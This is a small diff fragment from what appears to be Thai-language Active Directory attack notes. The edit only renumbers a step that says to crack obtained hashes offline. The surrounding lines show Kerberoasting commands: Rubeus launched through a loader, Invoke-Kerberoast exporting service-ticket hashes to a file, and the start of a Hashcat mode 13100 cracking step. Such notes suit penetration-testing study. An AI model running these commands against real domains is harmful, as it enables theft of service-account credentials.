@@ -50,7 +50,7 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args kerberoast /user:svcad
 Invoke-Kerberoast -OutputFormat Hashcat | Select-Object Hash | Out-File -FilePath hashes.txt
 ```
 
-**ขั้นที่ 3: เอา hash ที่ได้ไป crack offline (บนเครื่องตัวเอง)**
+**ขั้นที่ 2: เอา hash ที่ได้ไป crack offline (บนเครื่องตัวเอง)**
 
 ```powershell
 # ใช้ Hashcat (mode 13100 = Kerberos TGS-REP)
